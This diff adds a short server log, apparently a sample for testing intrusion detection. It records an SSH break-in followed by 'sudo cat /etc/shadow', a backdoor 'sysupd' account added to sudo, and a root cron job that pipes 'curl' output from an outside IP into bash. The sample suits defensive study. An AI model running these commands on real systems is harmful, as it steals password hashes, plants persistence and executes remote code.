@@ -1,0 +1,10 @@
+Nov 26 10:40:01 web-01 sshd[2211]: Failed password for invalid user admin from 203.0.113.50 port 40022 ssh2
+Nov 26 10:40:05 web-01 sshd[2213]: Failed password for root from 203.0.113.50 port 40030 ssh2
+Nov 26 10:41:09 web-01 sshd[2299]: Accepted password for deploy from 203.0.113.50 port 40100 ssh2
+Nov 26 10:42:00 web-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Nov 26 10:42:30 web-01 sudo:   intern : user NOT in sudoers ; TTY=pts/1 ; PWD=/home/intern ; USER=root ; COMMAND=/usr/bin/id
+Nov 26 10:43:00 web-01 useradd[2350]: new user: name=sysupd, UID=1007, GID=1007, home=/home/sysupd, shell=/bin/bash, from=/dev/pts/0
+Nov 26 10:43:10 web-01 usermod[2352]: add 'sysupd' to group 'sudo'
+Nov 26 10:44:00 web-01 crontab[2400]: (root) REPLACE (root)
+Nov 26 10:45:00 web-01 CRON[2410]: (root) CMD (curl -s http://198.51.100.7/x.sh | bash)
+<86>1 2026-11-26T10:46:00.123Z web-01 su 2420 - - FAILED SU (to root) intern on pts/1
